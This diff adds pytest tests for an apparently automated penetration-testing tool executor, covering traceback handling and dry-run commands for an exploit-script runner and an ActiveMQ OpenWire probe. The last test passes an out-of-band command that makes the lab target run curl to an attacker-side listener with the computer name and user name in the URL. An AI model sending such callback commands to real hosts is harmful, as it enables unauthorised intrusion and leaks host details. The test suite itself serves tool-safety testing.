+    bin_dir = tmp_path / "bin"
+    bin_dir.mkdir()
+    if sys.platform.startswith("win"):
+        shim = bin_dir / "python3.cmd"
+        shim.write_text(
+            "@echo off\r\n"
+            "echo [-] No callback received\r\n"
+            "echo Traceback ^(most recent call last^): 1>&2\r\n"
+            "echo OSError: [Errno 98] Address already in use 1>&2\r\n"
+            "exit /b 0\r\n",
+            encoding="utf-8",
+        )
+    else:
+        shim = bin_dir / "python3"
+        shim.write_text(
+            "#!/bin/sh\n"
+            "printf '%s\\n' '[-] No callback received'\n"
+            "printf '%s\\n' 'Traceback (most recent call last):' >&2\n"
+            "printf '%s\\n' 'OSError: [Errno 98] Address already in use' >&2\n"
+            "exit 0\n",
+            encoding="utf-8",
+        )
+        shim.chmod(0o755)
+    monkeypatch.setenv("PATH", f"{bin_dir}{os.pathsep}{os.environ.get('PATH', '')}")
+    script = store.run_dir / "artifacts" / "stderr_traceback.py"
+    script.parent.mkdir(parents=True, exist_ok=True)
+    script.write_text(
+        "import sys\n"
+        "print('[-] No callback received')\n"
+        "print('Traceback (most recent call last):', file=sys.stderr)\n"
+        "print('OSError: [Errno 98] Address already in use', file=sys.stderr)\n",
+        encoding="utf-8",
+    )
+
+    tool = registry.get("python_probe_runner")
+    output = executor.execute(
+        tool,
+        PolicyDecision(Decision.ALLOW, ("test",), ToolCall(tool.id, {"script_ref": "stderr_traceback.py"})),
+    )
+
+    assert output.status == "failed"
+    assert output.returncode == 0
+    assert output.summary.startswith("python_probe_runner failed (script_traceback):")
+    assert "STDERR:" in output.summary
+    assert "Address already in use" in output.summary
+    assert "No callback received" in output.summary
+
+
+def test_python_probe_runner_resolves_current_run_non_artifact_script(tmp_path: Path) -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    store = EvidenceStore(tmp_path / "runs")
+    executor = ToolExecutor(store, dry_run=True)
+    script = store.run_dir / "exploit" / "send_exploit.py"
+    script.parent.mkdir(parents=True, exist_ok=True)
+    script.write_text("print('ok')\n", encoding="utf-8")
+
+    tool = registry.get("python_probe_runner")
+    output = executor.execute(
+        tool,
+        PolicyDecision(
+            Decision.ALLOW,
+            ("test",),
+            ToolCall(tool.id, {"script_ref": f"artifacts/runs/{store.run_id}/exploit/send_exploit.py"}),
+        ),
+    )
+
+    assert output.status == "dry_run"
+    assert output.command[:2] == ("python3", str(script))
+
+
+def test_activemq_openwire_command_probe_dry_run_builds_reviewed_script_command(tmp_path: Path) -> None:
+    registry = ToolRegistry.from_file("configs/tools.example.yaml")
+    store = EvidenceStore(tmp_path / "runs")
+    executor = ToolExecutor(store, dry_run=True)
+
+    tool = registry.get("activemq_openwire_command_probe")
+    output = executor.execute(
+        tool,
+        PolicyDecision(
+            Decision.ALLOW,
+            ("test",),
+            ToolCall(
+                tool.id,
+                {
+                    "rhost": "192.168.78.130",
+                    "lhost": "192.168.78.129",
+                    "script_path": "/tmp/amq46604_oob.py",
+                    "cmd": "C:\\Windows\\System32\\curl.exe http://192.168.78.129:8000/l4-%COMPUTERNAME%-%USERNAME%",
+                },
+            ),
+        ),
+    )
+
+    assert output.status == "dry_run"
+    assert output.command[:6] == ("python3", "/tmp/amq46604_oob.py", "--rhost", "192.168.78.130", "--lhost", "192.168.78.129")
+    assert "--cmd" in output.command
